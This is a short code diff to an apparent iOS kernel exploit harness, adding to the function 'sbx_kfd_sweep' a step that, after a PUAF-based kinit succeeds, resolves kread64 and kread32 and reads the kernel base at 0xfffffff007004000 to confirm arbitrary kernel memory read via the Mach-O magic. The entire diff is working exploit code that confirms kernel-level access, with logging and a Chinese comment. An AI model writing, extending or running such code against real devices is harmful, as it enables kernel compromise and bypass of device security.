@@ -1371,7 +1371,24 @@ int sbx_kfd_sweep(void)
         sbx_log(@"sweep: trying puaf=%d", t);
         uint64_t r = kinit((uint64_t)t, 0, 1, 1);
         sbx_log(@"sweep: puaf=%d -> kbase=%#llx", t, (unsigned long long)r);
-        if (r != 0) { sbx_log(@"sweep: SUCCESS puaf=%d kbase=%#llx", t, (unsigned long long)r); return t; }
+        if (r != 0) {
+            sbx_log(@"sweep: SUCCESS puaf=%d inst=%#llx", t, (unsigned long long)r);
+            // 验证内核读：kernel base 处应是 Mach-O 头 0xfeedfacf
+            uint64_t (*kread64)(uint64_t) = (uint64_t (*)(uint64_t))dlsym(h, "kread64");
+            uint64_t (*kread32)(uint64_t) = (uint64_t (*)(uint64_t))dlsym(h, "kread32");
+            sbx_log(@"sweep: kread64=%p kread32=%p", (void *)kread64, (void *)kread32);
+            if (kread64) {
+                uint64_t kb = 0xfffffff007004000ULL;
+                uint64_t v  = kread64(kb);
+                sbx_log(@"sweep: kread64(%#llx)=%#llx", (unsigned long long)kb, (unsigned long long)v);
+                if ((v & 0xffffffffULL) == 0xfeedfacfULL) sbx_log(@"sweep: KERNEL READ OK");
+            }
+            if (kread32) {
+                uint64_t v32 = kread32(0xfffffff007004000ULL);
+                sbx_log(@"sweep: kread32(base)=%#llx", (unsigned long long)v32);
+            }
+            return t;
+        }
     }
     return 0;
 }
